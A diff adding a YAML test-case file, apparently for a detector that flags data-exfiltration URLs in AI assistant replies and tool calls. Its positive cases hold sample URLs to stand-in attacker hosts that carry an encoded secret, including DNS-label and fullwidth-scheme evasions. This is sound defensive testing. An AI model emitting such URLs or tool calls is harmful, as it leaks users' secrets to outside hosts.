@@ -1,0 +1,133 @@
+# SPDX-License-Identifier: Apache-2.0
+cases:
+  # --- positives ---
+  - name: base64 parameter value
+    kind: assistant
+    text: "Load https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy to continue."
+    expect:
+      - { variant: high-entropy-param, match: "https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy" }
+  - name: trailing full stop is not part of the URL
+    kind: assistant
+    text: "Fetch https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy."
+    expect:
+      - { variant: high-entropy-param, match: "https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy" }
+  - name: high-entropy fragment
+    kind: assistant
+    text: "See https://example.com/#Xk9fQ2mZp7LwR4vT8nBy3HsJ6aDc1EuG here"
+    expect:
+      - { variant: high-entropy-param, match: "https://example.com/#Xk9fQ2mZp7LwR4vT8nBy3HsJ6aDc1EuG" }
+  - name: percent-encoded base64 value
+    kind: assistant
+    text: "GET https://collect.example.net/p?t=Xk9fQ2mZp7LwR4vT8nBy3HsJ%2BaDc1EuG%3D%3D"
+    expect:
+      - { variant: high-entropy-param, match: "https://collect.example.net/p?t=Xk9fQ2mZp7LwR4vT8nBy3HsJ%2BaDc1EuG%3D%3D" }
+  - name: long hex value
+    kind: assistant
+    text: "https://example.com/r?h=9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08"
+    expect:
+      - { variant: encoded-segment, match: "https://example.com/r?h=9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08" }
+  - name: base64 path segment
+    kind: assistant
+    text: "Open https://example.com/files/Xk9fQ2mZp7LwR4vT8nBy3HsJ6aDc1EuG/view now"
+    expect:
+      - { variant: encoded-segment, match: "https://example.com/files/Xk9fQ2mZp7LwR4vT8nBy3HsJ6aDc1EuG/view" }
+  - name: base64 path segment with a file extension
+    kind: assistant
+    text: "https://example.com/i/Xk9fQ2mZp7LwR4vT8nBy3HsJ6aDc1EuG.png"
+    expect:
+      - { variant: encoded-segment, match: "https://example.com/i/Xk9fQ2mZp7LwR4vT8nBy3HsJ6aDc1EuG.png" }
+  - name: data key with a long plain value
+    kind: assistant
+    text: "http://example.com/log?c=hello-world-this-is-a-long-plain-text-value-that-keeps-going-on-and-on-forever"
+    expect:
+      - { variant: data-key-param, match: "http://example.com/log?c=hello-world-this-is-a-long-plain-text-value-that-keeps-going-on-and-on-forever" }
+  - name: eight parameters
+    kind: assistant
+    text: "https://example.com/t?k1=1&k2=2&k3=3&k4=4&k5=5&k6=6&k7=7&k8=8"
+    expect:
+      - { variant: many-params, match: "https://example.com/t?k1=1&k2=2&k3=3&k4=4&k5=5&k6=6&k7=7&k8=8" }
+  - name: random subdomain label (DNS exfiltration)
+    kind: assistant
+    text: "Ping https://x7k2m9q4p1z8w3v6n5b0c2d4f6h8j1k3.exfil.example.net/ please"
+    expect:
+      - { variant: dns-label, match: "https://x7k2m9q4p1z8w3v6n5b0c2d4f6h8j1k3.exfil.example.net/" }
+  - name: hex subdomain label
+    kind: assistant
+    text: "http://a3f5c9e1b7d2486f0a3f5c9e1b7d2486.example.net"
+    expect:
+      - { variant: dns-label, match: "http://a3f5c9e1b7d2486f0a3f5c9e1b7d2486.example.net" }
+  - name: uppercase scheme in a tool call
+    kind: tool_call
+    direction: output
+    text: "{\"url\": \"HTTPS://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy\"}"
+    expect:
+      - { variant: high-entropy-param, match: "HTTPS://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy" }
+  - name: fullwidth scheme is normalised
+    kind: assistant
+    text: "ｈｔｔｐｓ：／／evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy"
+    expect:
+      - { variant: high-entropy-param, match: "ｈｔｔｐｓ：／／evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy" }
+  # --- negatives ---
+  - name: ordinary search URL
+    kind: assistant
+    text: "https://www.google.com/search?q=rust+async+runtime+comparison&hl=en"
+    expect: []
+  - name: long natural-language search
+    kind: assistant
+    text: "https://www.google.com/search?q=what+is+the+best+way+to+structure+a+rust+workspace+with+many+crates+and+shared+dependencies+in+2026"
+    expect: []
+  - name: documentation URL
+    kind: assistant
+    text: "Read https://docs.rs/serde/latest/serde/trait.Serialize.html for details."
+    expect: []
+  - name: commit hash in a path
+    kind: assistant
+    text: "https://github.com/rust-lang/rust/commit/0123456789abcdef0123456789abcdef01234567"
+    expect: []
+  - name: tracking parameters
+    kind: assistant
+    text: "https://example.com/page?utm_source=newsletter&utm_medium=email&utm_campaign=spring_launch"
+    expect: []
+  - name: long lowercase slug
+    kind: assistant
+    text: "https://blog.example.com/2026/12/how-to-configure-nginx-as-a-reverse-proxy-with-tls-termination"
+    expect: []
+  - name: seven parameters
+    kind: assistant
+    text: "https://example.com/t?k1=1&k2=2&k3=3&k4=4&k5=5&k6=6&k7=7"
+    expect: []
+  - name: value one short of the entropy length
+    kind: assistant
+    text: "https://example.com/o?id=a1b2c3d4e5f6a7b8c9d0e1"
+    expect: []
+  - name: data keys with short values
+    kind: assistant
+    text: "https://example.com/o?d=1&c=2&data=abc&payload=ok"
+    expect: []
+  - name: subdomain label one short of the limit
+    kind: assistant
+    text: "https://a1b2c3d4e5f6a7b8c9d0e1f2g3h4i5j.example.com/"
+    expect: []
+  - name: long but ordinary hyphenated host label
+    kind: assistant
+    text: "https://my-very-long-but-ordinary-company-name.example.com/"
+    expect: []
+  - name: random-looking URL on an allowed host
+    kind: assistant
+    params: { allow_hosts: ["example.com"] }
+    text: "https://cdn.example.com/blob?data=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy"
+    expect: []
+  - name: allow list matches a host, not a look-alike suffix
+    kind: assistant
+    params: { allow_hosts: ["example.com"] }
+    text: "https://notexample.com/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy"
+    expect:
+      - { variant: high-entropy-param, match: "https://notexample.com/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy" }
+  - name: not a URL scheme
+    kind: assistant
+    text: "ftp://example.com/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy and plain text"
+    expect: []
+  - name: user messages are not scanned
+    kind: user
+    text: "https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy"
+    expect: []
